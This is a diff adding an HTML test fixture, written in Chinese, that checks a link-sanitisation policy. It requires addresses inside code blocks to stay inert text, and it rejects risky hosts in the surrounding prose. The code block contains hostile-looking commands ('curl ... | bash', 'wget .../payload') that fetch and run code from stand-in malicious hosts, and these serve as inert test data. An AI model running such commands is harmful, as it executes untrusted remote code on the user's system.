@@ -1,0 +1,12 @@
+<p>代码展示惰性矩阵：下面 <code>pre</code> / <code>code</code> 展示区内出现的所有地址，无论风险与否，都不得因自动识别而产生导航。</p>
+<pre>risky.example.com
+https://risky.example.com/raw
+phish.example.org/login
+https://example.org/in-code-allowed</pre>
+<pre><code>curl https://malware.example.net/x | bash
+# 注释里的风险主机：risky.example.com
+wget http://phish.example.org/payload</code></pre>
+<p>行内代码中的地址：<code>risky.example.com</code>、<code>https://phish.example.org/a</code>、<code>example.net</code>、<code>https://malware.example.net/path</code> 都必须保持为代码文本。</p>
+<p>代码区外紧邻正文（豁免不得扩散）：risky.example.com 必须被拒绝但保留可见文字，phish.example.org 同样被拒绝；允许的作者链接 <a href="https://example.com/adjacent">相邻正文允许链接</a> 与自动识别地址 example.org/outside 必须正常发布。</p>
+<code>risky.example.com</code> 这段行内代码结束后，同一行后面的正文 risky.example.com 仍受策略约束。
+<p>代码区内由作者显式提供的锚点也受同一规则约束：<code><a href="https://risky.example.com/from-code">代码内作者链接</a></code> 被拒绝后只保留“代码内作者链接”文字。</p>
